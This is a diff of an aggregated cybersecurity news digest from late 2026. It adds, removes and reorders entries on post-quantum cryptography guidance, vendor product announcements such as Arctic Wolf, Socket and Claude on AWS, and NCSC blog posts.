+Okta is aware of the joint statement issued on 2 December 2026 by the Office of the National Cyber Director, the National Security Agency and the Cybersecurity and Infrastructure Security Agency, and of NSA’s accompanying guidance on the transition to post-quantum cryptography. While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to accelerate the transition to post-quantum cryptography.
+
+Our Cryptography Taskforce is accelerating work already underway, building on our ongoing infrastructure hardening to speed our transition to post-quantum standards. This will ensure Okta can adapt to new advancements quickly and continue to help our customers evolve their environments to be secure.
 
 ### [Kubernetes 1.38 - New security features](https://webflow.sysdig.com/blog/kubernetes-1-38-new-security-features)
 2026-12-03 · Falco / Sysdig Blog · Falco / Sysdig
@@ -21735,52 +22469,6 @@ All third-party product names, logos, and brands mentioned in this publication a
 
 This blog post may contain forward-looking statements. Please refer to the Forward-Looking Statements section in our most recent quarterly earnings press release for important information about the risks associated with forward-looking statements, including the risk factors discussed in our most recent quarterly report on Form 10-Q and other filings with the U.S. Securities and Exchange Commission.
 
-### [Managing Security Operations from Anywhere with the Arctic Wolf Mobile App](https://arcticwolf.com/resources/blog/managing-security-operations-from-anywhere-with-the-arctic-wolf-mobile-app/)
-2026-12-02 · Arctic Wolf Blog · Arctic Wolf
-Evidence: first-party · single source · full text
-
-> It surfaces summaries first and lets admins drill into details only when a detail matters
-
-Security operations do not stop when an admin leaves the office. An investigation can open during a board meeting, and a critical patch can need approval during a customer visit. Waiting for a laptop to review these items slows the response, and in security, time matters. The Arctic Wolf® Mobile app gives admins mobile access to key views from the Aurora® Superintelligence Platform, so they can stay informed and act from anywhere.
-
-Why Admins Need Security Visibility on the Move
-
-Admins often need time-sensitive answers. They want to know whether an investigation is still open, whether a support request needs a reply, and whether a risk score has changed. Getting those answers takes much longer when an admin must go to the office or log in to a workstation.
-
-Visibility gaps create real risk. If telemetry stops flowing from a source, an admin may not notice until a later review. If a high-priority vulnerability waits for approval, the patch window can close before anyone acts. A mobile view keeps these signals in front of admins when they are away from their desks.
-
-The Arctic Wolf Mobile app is built for these moments. It surfaces summaries first and lets admins drill into details only when a detail matters. Who is it for? It is designed for admins who oversee security operations and need timely access to investigations, tickets, risk exposure, and telemetry health.
-
-How the Mobile App Puts Investigations and Tickets in Reach
-
-The app opens to the activity page. By default, it lists current, open investigations, so admins see what needs attention first. Support tickets and tasks are available from the same area, and admins can switch between them to find the item they need.
-
-Icons in the top right corner let admins filter and sort each list. An admin can narrow a list to a specific status or reorder it to match their workflow. There is also an option to open a new support request. An issue can be logged the moment it appears, rather than after the admin returns to a desktop.
-
-Selecting an incident opens its summary. From that view, admins can reassign the ticket to another team member or close it when the work is complete. Those actions keep ownership clear, even when the team works across different schedules.
-
-Admins also need context to make good decisions. From the incident view, they can open the Aurora Security Assistant. The assistant provides further insight and background on the incident, so admins can decide on next steps without switching tools. The result is a direct path from notification to action, all within one app.
-
-Risk, Monitoring, and Reports on the Go
-
-Customers with Aurora Exposure Management will also have a risk tab that summarizes their exposure. The tab shows high-level risk information and an overview of the top risks. Selecting a risk reveals the detail, including what the risk is, which assets it affects, and the recommended remediation. Admins can review that context before they decide whether a change needs immediate attention.
-
-For customers with the Resolve add-on, patching is also a self-service capability of the app. Admins can apply a patch immediately, or schedule a deployment with customizable options. That flexibility lets them respond to urgent exposures right away and plan routine changes around maintenance windows.
-
-The monitoring view shows the status of Arctic Wolf telemetry sources. Admins can see the health of each category and open the supporting details to find where a source needs attention. Telemetry gaps can hide problems, so this view keeps source health visible between formal reviews.
-
-The reports tab gives mobile access to every delivered PDF report. Admins can download reports and share them with team members. That makes it easier to brief leadership or align a team after a review.
-
-For multi-tenant organizations, the app includes a customer switcher. Tapping the customer name at the top of the screen opens a list of related organizations. Admins can view the parent account and each child account from one place, which keeps oversight consistent across the business.
-
-Get Started and Watch the Demo
-
-The Arctic Wolf Mobile app is available in the Apple App Store and on Google Play. It supports English, French, and Japanese, so teams can work in the language they prefer. Download the app to access investigations, tickets, risk, monitoring, and reports from anywhere.
-
-Seeing the app in action is the fastest way to judge its value. Watch the demo to witness these workflows in action.
-
-This blog may include forward-looking statements. These reflect our current views and are subject to change. They are not guarantees, and actual results may vary.
-
 ### [How do you build securely when AI is writing more of the code?](https://blog.github.com/security/application-security/how-do-you-build-securely-when-ai-is-writing-more-of-the-code/)
 2026-12-02 · GitHub Security Blog
 Evidence: first-party · single source · full text
@@ -21878,62 +22566,6 @@ Put security into your next change
 Next time you work with an agent, run /security-review in the Copilot app, Copilot CLI, or Copilot Chat in VS Code to check your changes for vulnerabilities before opening a pull request.
 
 The post How do you build securely when AI is writing more of the code? appeared first on The GitHub Blog.
-
-### [New Alerts UI, Repository Monitoring, and Alert Management Features](https://socket.dev/blog/new-alerts-ui-and-alert-management?utm_medium=feed)
-2026-12-02 · Socket
-Evidence: first-party · single source · full text
-
-> For day three of Socket Launch Week, we're highlighting a major overhaul of the Socket dashboard, shaped by extensive customer feedback
-
-When you're managing hundreds of security findings, quickly identifying which alerts need urgent attention is essential. For day three of Socket Launch Week, we're highlighting a major overhaul of the Socket dashboard, shaped by extensive customer feedback.
-
-We worked closely with customers to understand how they prioritize findings, navigate alerts, and investigate issues across their repositories. After multiple rounds of research, feedback, and design iterations, we've reworked the Organization Alerts experience around how security teams actually use it. The improvements extend across the dashboard, with expanded repository monitoring and more powerful search and filtering capabilities.
-
-A New Experience for Investigating Security Alerts #
-
-The redesigned Organization Alerts interface makes it easier to identify high-priority findings and investigate them without losing context.
-
-Alerts are organized into expandable rows showing affected repositories, branches, and dependency versions. Selecting a finding opens a side drawer with detection details, reachability evidence, and remediation options, eliminating the need to open separate pages or manually scroll through long lists of affected instances.
-
-We've also improved the accuracy of alert data and filtering, addressing frustrations customers raised during our research. Teams can narrow results to precisely the findings they're looking for and customize their views around the information that's relevant to them.
-
-The response to the redesign has been encouraging. As one customer put it, “this UI is night and day.”
-
-Resolve Alerts and Keep Track of Security Decisions
-
-We've also introduced Mark as Resolved, giving security teams a more structured way to manage findings they've already investigated.
-
-You can resolve individual alerts or multiple alerts at once, record why a finding was resolved, and add comments to document the decision. Resolved findings move out of the active alerts list but remain accessible for future review.
-
-Socket also remembers those decisions. When the same finding appears in a subsequent scan, it can be automatically resolved based on the scope of the original resolution. This helps teams avoid repeatedly investigating issues they've already addressed or explicitly accepted.
-
-Resolutions can be reversed, and teams can manage them programmatically through the Socket API.
-
-Monitor Security Across Multiple Repository Branches #
-
-Security findings aren't limited to a repository's default branch. Teams often maintain multiple release branches, staging environments, and older supported versions of their applications, each with its own dependency risks.
-
-Socket now supports multi-branch organization alert monitoring, expanding visibility beyond main or master.
-
-Organizations can configure additional tracked branches using branch names or glob patterns. Socket then includes those branches in organization-wide alerts and notifications, with findings organized by repository label, repository, and branch.
-
-This makes it possible to see which branches contain a vulnerable dependency, identify differences between deployed versions, and monitor security across multiple active release lines from the same dashboard.
-
-Faster Search and Filtering Across the Dashboard #
-
-We've also shipped several improvements that make everyday security investigations easier.
-
-Find PR scans faster. The Scans dashboard now supports searching pull request history by repository, branch, PR number, title, or author. New date filters help narrow the results to a specific period, and searches are preserved in the URL so filtered views can be shared with teammates.
-
-Focus on recently created alerts. The Active Alerts page now supports creation-date filtering, with presets for today and the last 7, 14, 30, or 90 days, plus custom date ranges. Filters are also preserved in saved views, making it easier to monitor new findings over time.
-
-Keep dependency filters when changing views. Switching between Directs and No grouping on a scan report no longer resets your dependency filters. Search terms and selections carry over, so you can explore the same results in different ways without starting over.
-
-Find repositories by policy configuration. New Security Policy and License Policy filters on the Repositories page help identify which repository labels have policies enabled or disabled, making it easier to review policy coverage across an organization.
-
-Available Now in Socket #
-
-All of these improvements are available today. Explore the new capabilities in your Socket dashboard and let us know what you think. We welcome your feedback as we continue improving the experience.
 
 ### [Cybersecurity Predictions for 2027: Speed and Proof Redefine Cyber Risk](https://blog.qualys.com/product-tech/2026/12/02/cybersecurity-predictions-2027-speed-and-proof)
 2026-12-02 · Qualys Blog · Qualys
@@ -22254,7 +22886,7 @@ Security Operations 2027 Predictions (Cybersecurityos), October 21, 2026
 LevelBlue TTP Briefing Q3 2026, October 28, 2026
 
 ### [Varlock is joining Cloudflare](https://blog.cloudflare.com/varlock-joins-cloudflare/)
-2026-12-02 · Cloudflare Security · Cloudflare
+2026-12-02 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > Using AI introduces whole new classes of exploits, like prompt injection, while also accelerating the pace of traditional vulnerabilities and supply chain attacks
@@ -22635,6 +23267,10 @@ Evidence: first-party · single source · full text
 
 If you encounter a Cloudflare bug, blocker, or workaround, offer to draft a report. Follow [Agent feedback](https://developers.cloudflare.com/cf/agent-feedback/index.md) for the project review prompt and submission options. Show the redacted report to the user and submit it only with their explicit approval. Skip reporting if there is no concrete Cloudflare issue.
 
+### [Cisco agrees with F.A.A.'s conclusion on groundstop](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-agrees-with-f-a-a-conclusion-on-groundstop.html?source=rss)
+2026-12-02 · Cisco Newsroom · Cisco Security
+Evidence: first-party · single source · no text
+
 ### [An AI super-agent for 90,000 employees? Cisco’s doing it.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/an-ai-super-agent-for-90-000-employees-cisco-doing-it.html?source=rss)
 2026-12-02 · Cisco Newsroom · Cisco Security
 Evidence: first-party · single source · full text
@@ -22694,10 +23330,6 @@ From there, everything changed.
 Greg Sylvester, vice president for enterprise AI platforms and infrastructure at Cisco, outlined just a few ways employees are leaning into that active experience. And he predicts bigger gains to come.
 
 “People have been using MyAgent to prepare for meetings, organize priorities, draft follow-ups, create content, as well as repeat common workflows. These are practical productivity gains, but they also point to something bigger: a whole new way of working. Once employees give MyAgent context and teach it how they work, it supports them in all new ways.”
-
-### [Cisco agrees with F.A.A.'s conclusion on groundstop](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-agrees-with-f-a-a-conclusion-on-groundstop.html?source=rss)
-2026-12-02 · Cisco Newsroom · Cisco Security
-Evidence: first-party · single source · no text
 
 ### [Outsourced IT? Make Cyber Essentials easier](https://www.ncsc.gov.uk/blogs/outsourced-it-make-cyber-essentials-easier)
 2026-12-02 · NCSC UK
@@ -23061,6 +23693,10 @@ Haigh acknowledged that none of the above is new advice.
 
 “The tools, standards and frameworks that can protect the UK from conventional and AI-powered cyber-attacks already exist,” he concluded. “What is new is the urgency with which these need to be implemented and assured.”
 
+### [India Inc cybersecurity budgets set to go up: PwC | Business Standard - newspaper](https://news.google.com/rss/articles/CBMitgFBVV95cUxOSURJZ2NtQU90MHJFbTkwbkU0QWVoVGUtdVU5dm5hR1BPNjlOQ0tuX3RnV3NQNHhqdGFxMThQdU82WWZVbzMwWC0tLWJHUWxNMVdCVzdZWEVBVjVPczFzMTNqT205NmI3RUVfX2xJa3hUMnEwTWprMng3Y3VPa0hwOVltLW13cUJDNjVfQTU0c0s2VjRTZjJtU05CWFJ5RW8yZzBEMWNRNGRvOFQ1REI5S3gzdEpCdw?oc=5)
+2026-12-02 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [The 2026 Ultimate Guide to Firewalls](https://news.google.com/rss/articles/CBMiUkFVX3lxTE13ZFlhV004d2dCQ0VlT2FuenVrc0JFU1JUdFBlQUNaUjVWajY1UnhDdm9xR1VOVFl3UzVYMzFMTjc0cTZicnFoZndHWmVza1c4Snc?oc=5)
 2026-12-02 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
@@ -23082,6 +23718,72 @@ Evidence: first-party · 10 sources · full text
 A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
 
 We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
+
+### [Run Claude on premises via AWS AI Factories](https://claude.com/resources/articles/run-claude-on-premises-via-AWS-AI-factories)
+2026-12-02 · Claude Blog · Anthropic
+Evidence: first-party · single source · full text
+
+> New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs
+
+Claude via AWS AI Factories is now available, allowing enterprises to run Claude in their own data center, on a dedicated deployment that AWS builds and operates.* With AWS AI Factories, customers provide the data center space, power, and cooling, and AWS holds the deployment to the same security and operational standards as any AWS Region. Claude is served through Amazon Bedrock inside the AWS AI Factory, with inference running entirely on AI infrastructure in the customer's own data center, so inputs and outputs stay on premises.
+
+Built for regulated and sovereign workloads
+
+Customers across industries want to run the most capable AI models in their own data centers. Some need dedicated compute, while others are working in a highly regulated industry or under strict data sovereignty laws that require keeping data on premises. Chip makers protecting sensitive IP, trading firms running a proprietary strategy, and national agencies that need sovereign infrastructure for cyber defense could all benefit from running Claude on critical workloads. But standing up the required AI infrastructure requires specialized expertise, years of effort, and adds ongoing operational complexity.
+
+Claude via AWS AI Factories removes these barriers, so you can:
+
+Access Claude's latest models: Build agents and applications with Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable models will vary by geography. New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs.
+
+Keep sensitive data on premises: Inference runs entirely on infrastructure in your data center, with prompts and outputs staying in your own environment. Anthropic’s Enterprise Frontier Safeguards (in public beta) will be available.
+
+Let AWS handle the infrastructure: AWS deploys and operates your data center, and you and AWS jointly agree on operator nationality and security clearance. Once live, your AI Factory connects to the AWS services, tools, and data pipelines you already use.
+
+### [New ways to build with Claude on AWS](https://claude.com/resources/articles/new-ways-to-build-with-claude-on-aws)
+2026-12-02 · Claude Blog · Anthropic
+Evidence: first-party · single source · full text
+
+> New: Claude via AWS AI Factories Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't...
+
+This week at re:Invent, we’re announcing two new ways to build with Claude on AWS: Claude Managed Agents for Amazon Bedrock and Claude via AWS AI Factories.
+
+Claude Managed Agents for Amazon Bedrock (opens in new tab) lets teams build and run agents that can work for hours at a time, with AWS operating the service and processing the data.
+
+Claude via AWS AI Factories (opens in new tab) brings Claude models into a customer’s own data center, on infrastructure that AWS deploys and operates.
+
+New: Claude Managed Agents for Amazon Bedrock
+
+Running an agent for hours usually means building an environment to run it and a way to save its progress. With Claude Managed Agents for Amazon Bedrock, now in public preview, AWS operates the service that handles both. Teams can build with Claude Managed Agents under the AWS governance controls they already use, including IAM to manage agent access and CloudTrail to log activity.
+
+Claude Managed Agents is ideal for long-running complex work that spans many systems. A manufacturer, for example, could build an agent to move a decades-old system to a modern language while its engineers review the changes. A financial services firm could use an agent to test controls ahead of an audit and report what needs fixing. Software companies could build agents into their own products for their customers, like a project management tool where an agent drafts a campaign brief based on a project’s tasks and files, and then returns it for review.
+
+New: Claude via AWS AI Factories
+
+Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't been available until now. With Claude via AWS AI Factories, AWS and Anthropic are bringing Claude models on premises for the first time.
+
+Customers will have access to Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable will vary by geography. With AWS AI Factories, inference runs entirely in the customer’s own data center, so prompts and outputs stay on premises by default.
+
+For example, a bank operating in a country where regulations require account records to remain in its own data centers could work with Claude for critical work, like fraud prevention or anti-money laundering investigations that need to correlate sensitive financial activity across millions of transactions.
+
+Enterprise Frontier Safeguards for AWS customers
+
+As customers decide how to build with Claude on AWS, many in regulated industries like financial services and healthcare need to prevent misuse of AI, without giving up control over where their data is stored or who has access to it. Enterprise Frontier Safeguards (EFS), developed with more than 100 customers and with cloud partners including AWS, provides state-of-the-art detection of sophisticated misuse while remaining compatible with zero data retention (ZDR). With EFS, automated safety monitoring analyzes data stored directly on infrastructure controlled by the customer.
+
+EFS is in public beta for eligible customers and will also be available in AWS AI Factories. On Amazon Bedrock, AWS operates the safeguards. Once the customer connects its own Amazon S3 bucket, prompts and responses stay within the AWS boundary, in storage the customer controls, and findings go to the customer’s own team. Neither Anthropic nor AWS retains the customer’s data. EFS doesn't currently cover Claude Managed Agents sessions.
+
+Other ways to build with Claude and AWS
+
+Many companies choose based on who will work with Claude, whether that’s developers building products or employees doing everyday work. They also consider whether they want AWS or Anthropic to operate the service. Customers can combine options as their needs change.
+
+Claude on Amazon Bedrock: Developers build with Claude models through AWS’s own service. This option suits customers that want AWS as their data processor or inference kept in a supported geography, and it includes select models in AWS GovCloud (US).
+
+Claude Platform on AWS: Developers can access the full Claude Platform, operated by Anthropic. New features and betas typically arrive the same day as on the native Claude Platform.
+
+Claude Enterprise in AWS Marketplace: Companies can give employees Chat, Claude Cowork, and Claude Code in a single seat, with enterprise admin controls.
+
+Claude Desktop on Amazon Bedrock: Employees work in the Claude desktop app, including Chat, Claude Cowork, and Claude Code, with requests running through Amazon Bedrock in the company’s own AWS account.
+
+To get started, contact your AWS or Anthropic account team.
 
 ### [Wellbeing and AI use: A study of 2,000 Claude users](https://www.anthropic.com/research/wellbeing-ai-use)
 2026-12-02 · Anthropic Research · Anthropic
@@ -23228,72 +23930,6 @@ Linking these metrics to product features: Correlations can’t tell us what wou
 Learning from people outside Anthropic: In September, we convened a group of outside experts in wellbeing science, product design, faith and wisdom traditions, and health AI governance to discuss wellbeing and how we might measure it, and to evaluate self-determination theory as our starting point. We’re continuing to evaluate this framework for assessing and measuring wellbeing, and extending these conversations.
 
 Opening up the data: We’re piloting a researcher access program to give external researchers privacy-protective access to Claude usage data for their own independent studies so that we can enable more studies on how AI is used, and how it affects people’s lives.
-
-### [Run Claude on premises via AWS AI Factories](https://claude.com/resources/articles/run-claude-on-premises-via-AWS-AI-factories)
-2026-12-02 · Claude Blog · Anthropic
-Evidence: first-party · single source · full text
-
-> New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs
-
-Claude via AWS AI Factories is now available, allowing enterprises to run Claude in their own data center, on a dedicated deployment that AWS builds and operates.* With AWS AI Factories, customers provide the data center space, power, and cooling, and AWS holds the deployment to the same security and operational standards as any AWS Region. Claude is served through Amazon Bedrock inside the AWS AI Factory, with inference running entirely on AI infrastructure in the customer's own data center, so inputs and outputs stay on premises.
-
-Built for regulated and sovereign workloads
-
-Customers across industries want to run the most capable AI models in their own data centers. Some need dedicated compute, while others are working in a highly regulated industry or under strict data sovereignty laws that require keeping data on premises. Chip makers protecting sensitive IP, trading firms running a proprietary strategy, and national agencies that need sovereign infrastructure for cyber defense could all benefit from running Claude on critical workloads. But standing up the required AI infrastructure requires specialized expertise, years of effort, and adds ongoing operational complexity.
-
-Claude via AWS AI Factories removes these barriers, so you can:
-
-Access Claude's latest models: Build agents and applications with Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable models will vary by geography. New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs.
-
-Keep sensitive data on premises: Inference runs entirely on infrastructure in your data center, with prompts and outputs staying in your own environment. Anthropic’s Enterprise Frontier Safeguards (in public beta) will be available.
-
-Let AWS handle the infrastructure: AWS deploys and operates your data center, and you and AWS jointly agree on operator nationality and security clearance. Once live, your AI Factory connects to the AWS services, tools, and data pipelines you already use.
-
-### [New ways to build with Claude on AWS](https://claude.com/resources/articles/new-ways-to-build-with-claude-on-aws)
-2026-12-02 · Claude Blog · Anthropic
-Evidence: first-party · single source · full text
-
-> New: Claude via AWS AI Factories Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't...
-
-This week at re:Invent, we’re announcing two new ways to build with Claude on AWS: Claude Managed Agents for Amazon Bedrock and Claude via AWS AI Factories.
-
-Claude Managed Agents for Amazon Bedrock (opens in new tab) lets teams build and run agents that can work for hours at a time, with AWS operating the service and processing the data.
-
-Claude via AWS AI Factories (opens in new tab) brings Claude models into a customer’s own data center, on infrastructure that AWS deploys and operates.
-
-New: Claude Managed Agents for Amazon Bedrock
-
-Running an agent for hours usually means building an environment to run it and a way to save its progress. With Claude Managed Agents for Amazon Bedrock, now in public preview, AWS operates the service that handles both. Teams can build with Claude Managed Agents under the AWS governance controls they already use, including IAM to manage agent access and CloudTrail to log activity.
-
-Claude Managed Agents is ideal for long-running complex work that spans many systems. A manufacturer, for example, could build an agent to move a decades-old system to a modern language while its engineers review the changes. A financial services firm could use an agent to test controls ahead of an audit and report what needs fixing. Software companies could build agents into their own products for their customers, like a project management tool where an agent drafts a campaign brief based on a project’s tasks and files, and then returns it for review.
-
-New: Claude via AWS AI Factories
-
-Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't been available until now. With Claude via AWS AI Factories, AWS and Anthropic are bringing Claude models on premises for the first time.
-
-Customers will have access to Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable will vary by geography. With AWS AI Factories, inference runs entirely in the customer’s own data center, so prompts and outputs stay on premises by default.
-
-For example, a bank operating in a country where regulations require account records to remain in its own data centers could work with Claude for critical work, like fraud prevention or anti-money laundering investigations that need to correlate sensitive financial activity across millions of transactions.
-
-Enterprise Frontier Safeguards for AWS customers
-
-As customers decide how to build with Claude on AWS, many in regulated industries like financial services and healthcare need to prevent misuse of AI, without giving up control over where their data is stored or who has access to it. Enterprise Frontier Safeguards (EFS), developed with more than 100 customers and with cloud partners including AWS, provides state-of-the-art detection of sophisticated misuse while remaining compatible with zero data retention (ZDR). With EFS, automated safety monitoring analyzes data stored directly on infrastructure controlled by the customer.
-
-EFS is in public beta for eligible customers and will also be available in AWS AI Factories. On Amazon Bedrock, AWS operates the safeguards. Once the customer connects its own Amazon S3 bucket, prompts and responses stay within the AWS boundary, in storage the customer controls, and findings go to the customer’s own team. Neither Anthropic nor AWS retains the customer’s data. EFS doesn't currently cover Claude Managed Agents sessions.
-
-Other ways to build with Claude and AWS
-
-Many companies choose based on who will work with Claude, whether that’s developers building products or employees doing everyday work. They also consider whether they want AWS or Anthropic to operate the service. Customers can combine options as their needs change.
-
-Claude on Amazon Bedrock: Developers build with Claude models through AWS’s own service. This option suits customers that want AWS as their data processor or inference kept in a supported geography, and it includes select models in AWS GovCloud (US).
-
-Claude Platform on AWS: Developers can access the full Claude Platform, operated by Anthropic. New features and betas typically arrive the same day as on the native Claude Platform.
-
-Claude Enterprise in AWS Marketplace: Companies can give employees Chat, Claude Cowork, and Claude Code in a single seat, with enterprise admin controls.
-
-Claude Desktop on Amazon Bedrock: Employees work in the Claude desktop app, including Chat, Claude Cowork, and Claude Code, with requests running through Amazon Bedrock in the company’s own AWS account.
-
-To get started, contact your AWS or Anthropic account team.
 
 ### [Bringing dots to more people in ChatGPT](https://openai.com/index/bringing-dots-to-more-people-in-chatgpt)
 2026-12-02 · OpenAI Blog
@@ -24573,6 +25209,10 @@ Datasheet
 
 Non-Human Identity Security Services
 
+### [Indian enterprises expect cybersecurity budgets to rise in FY27: PwC report](https://news.google.com/rss/articles/CBMi1wFBVV95cUxOLUdIUkJoelg2TkFPbUY1ZnpacVFKQjM4WXU3X2hBMTRMSkY3UE0yazBOd1F2OWEzZUw2YS1pRnhhZGpvQmF4TTlFUVJ2Ul9ObTRydjctMTVvT3NMYTQzVHNfX1R2dkNnbmV0S25MZUh6c1lEUTBqVWdYaHh2RjNTR2Q2cFBrSno1SWtWZEdZUFNlSFoyOEdoeTk1VTgxTGZUMGtOZWp0cnhtcGdHZ244dkpFNGxlZkNHenl4SzJZRUYzb2E4ZllSTHpUZmJWa1lHd3F1VWxHVdIB3AFBVV95cUxNSXhVLS15d0dkZ2ljcWt5R2NjZmJXdXpvRUVnVkRxeFFma0hnb2pXVUFhWHBiaFBwMXU4cl91QWZxcmdBaDdoRksyNEVxWURwempMaWZmTVpUYjVtQkdQZWlyaElsdlBtQlpuY25KLUVNU1RFdklRVDhwXzUtcFZvb1lfTXBGMGMxSWw0bnRqOF9EdnVxRDJwcUJGVWRPRWpzT0t4OFVrTE5hd1JqdFNWVVVHNEU0Vmh6bVpNZFhnQ21fdU5UZlgtb1l3SFFaRnFWell5V0JkS0xvSzJk?oc=5)
+2026-12-01 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [A major step change in AI's offensive cyber capability demands a response](https://www.ncsc.gov.uk/blogs/major-step-change-in-ais-offensive-cyber-capability-demands-response)
 2026-12-01 · NCSC UK
 Evidence: first-party · single source · full text
@@ -24635,16 +25275,20 @@ If this means that fewer quantum computing resources are required for a successf
 
 In any case, CISOs should focus on lower hanging fruit: the attack vectors that AI-powered threats are already taking advantage of, he added.
 
+### [India firms bracing for higher cybersecurity budgets in 2027: Survey](https://news.google.com/rss/articles/CBMi0wFBVV95cUxORkxsRi12SzktRHdlOVp5VHJtUVVuYVhLUlg2VTFudE9qY19LVzNzdXlQQWxWcVZUbnlwMllWNUxnbUpwRjZnZ0FsZ293THpmd2F5c2dNRk1iS2dCOWthMExXNy1JQ1ZoZ2xuM20wZnJNVjdvTHJWci10ajZDOUFtYmFZaElLQ3RLb0NQWTFPbDNjYVRYaUdLeGs0eVFhbEpLb042TFkzdjJaRUh5QkpGVlhuVDR3MURkZ3Q3NzdIMll6aDdrdUhmb3Z1WS1DYXhsS3Aw0gHYAUFVX3lxTFBMX1pDSVk1M1ZxelBSNW0zUDRSZkl2cktOZDdKYkp6ak1jRTM3SjRudzR5X3YwLTVlcWh0VzY0MGstWGdzbmVXQ3Y4bkRsN3JiaF9OOUNKTVMxb25ub2FqZG1tRlJ1aHZLVV9CSlEwNDhRZXg3VnRzVUxPajlSa1BPSjJKWWJZWU9teFY0bW91RG5rWm5mc3czUUR3NmVPTXBib2hWRUladDVuLWtzQ2NKVmxyV0VsSHo3VXNna1B4aEp5VUZBZlRJWHZ2bmx2c3hhaks4djd1cQ?oc=5)
+2026-12-01 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
+### [Key enterprise AI trends from the latest EY US AI Pulse Survey](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBkZHphVkUtalVqOXotVjZUZld0bGpOX0piMWhGQ3NUU0hTTDNwaWk0bGJCRFN3dVphanZOdVp5T28zWXRMZkVjZzZBUUI3TGVHWmpPTm50a24?oc=5)
+2026-12-01 · Google News: EY · EY
+Evidence: aggregator · aggregator only · no text
+
 ### [AI is taking jobs, but creating them in the cybersecurity field](https://news.google.com/rss/articles/CBMinwFBVV95cUxNZlh1dUoxcUxKV0VFNkIxcS1ja1dNLWF5U0RzajV1aHV4ZnFXa0tJaGVfaVdtZl9Zck9uWmtKS29ZbGFGdzVaWENKTUlLLUtBRElrZjJKN3IzSlR1RENwaGtFdVdwWE1lRHVjajhvSzh5X0g3cWxXM0VZbFZDU1laNzFxaDl6cUlkMDBSVnZFWGk4dFpLUm1LY1ZJZk5sa3c?oc=5)
 2026-12-01 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
 ### [UNCW Cybersecurity Conference Highlights Emerging Threats and Maritime Cyber Resilience](https://news.google.com/rss/articles/CBMi4gFBVV95cUxOaW9tUTFlM0V3aXM1bzJQNjI2cFJ5aWJfc3JHdG16MV9jYV9OSy1DTmFGQ1pNWnZ6YXMwejN4T2VuUUdhU29hMnR3MnFKWl9iSXRFU1BTR29mSXhqcEdhTkNjTVByOFZZRm1NZFZOS2ZHUUVYc3Y4N1NWR3pld0hhYWFZSXd0c19MdjByQ21hTkkwU2VPS2FEVzVBa2xKODlLbHppdWVOZjBMVUlsMDl1aEVUMXBqdUlJOFJpNHNLaDZ3YV9RRG0ySnFpZFY1emxldlVWY2dudjRmd1FqaTJLMVBB?oc=5)
 2026-12-01 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
-### [Key enterprise AI trends from the latest EY US AI Pulse Survey](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBkZHphVkUtalVqOXotVjZUZld0bGpOX0piMWhGQ3NUU0hTTDNwaWk0bGJCRFN3dVphanZOdVp5T28zWXRMZkVjZzZBUUI3TGVHWmpPTm50a24?oc=5)
-2026-12-01 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [183: S1REN](https://darknetdiaries.com/episode/183/)
@@ -25349,6 +25993,10 @@ See it live at AWS re:Invent booth #1385, or request a demo.
 2026-11-30 · Cisco Newsroom · Cisco Security
 Evidence: first-party · single source · no text
 
+### [In order to ensure that corporate money is properly managed, a fund check that was only conducted at..](https://news.google.com/rss/articles/CBMiT0FVX3lxTFBfc05rbnRHdXkwWTJROURZU0p5b0pBRDRDOUxkLU9rV19Fa1JSX0RkNzE5V19IMmtEbWhiaExZMGIteTJnbzJGN28tLXRWRjg?oc=5)
+2026-11-30 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [An Actual End-to-End Encrypted AI Chatbot Has Arrived—Sort Of](https://www.wired.com/story/bel-zero-end-to-end-encrypted-llm-research-preview/)
 2026-11-30 · Wired Security · Secureworks
 Evidence: press · single source · full text
@@ -25430,6 +26078,10 @@ Subscribe
 Brought to you by Knocknoc
 
 Knocknoc removes the attack surface of your assets.
+
+### [PwC at GITEX 2026](https://news.google.com/rss/articles/CBMiggFBVV95cUxPZk1jTkd3V251emxyUndieTZPR0Q4V1JXUTY1ajNfLUdMeFBPN3NvRnozZG9vLUdVVTM3ZEE2N0FMQkVwMFN4RFJERllOcnRoWnYzaTRKWWotaEZNUDNCUHNlX016QjdnOGRKSDRXa3psVW5WeGludTd0LXNHdUxiNG53?oc=5)
+2026-11-29 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
 
 ### [Week 48 – 2026](https://thisweekin4n6.com/2026/11/29/week-48-2026/)
 2026-11-29 · This Week in 4n6
@@ -26551,6 +27203,10 @@ Evidence: aggregator · aggregator only · no text
 
